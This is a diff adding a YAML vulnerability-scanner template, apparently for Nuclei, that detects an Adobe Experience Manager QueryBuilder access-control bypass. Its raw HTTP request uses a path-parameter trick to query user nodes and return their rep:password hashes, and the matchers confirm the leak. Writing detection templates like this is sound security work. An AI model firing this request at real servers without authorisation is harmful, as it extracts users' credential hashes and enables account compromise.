@@ -1,0 +1,31 @@
+id: aem-querybuilder-bypass
+info:
+  name: AEM QueryBuilder JSON Exposure - Bypass
+  severity: critical
+  tags:
+  - aem
+  - adobe
+  - exposure
+  - querybuilder
+  - vuln
+requests:
+- raw:
+  - 'GET /bin/querybuilder.json;x=''x/graphql/execute/json/x''?path=%2Fhome%2Fusers&type=rep%3AUser&p.hits=selective&p.properties=rep%3Apassword&p.limit=3
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"rep:password"'
+    - '"success":true'
+    - '"results":'
+    - '"hits":'
+  - type: status
+    status:
+    - 200
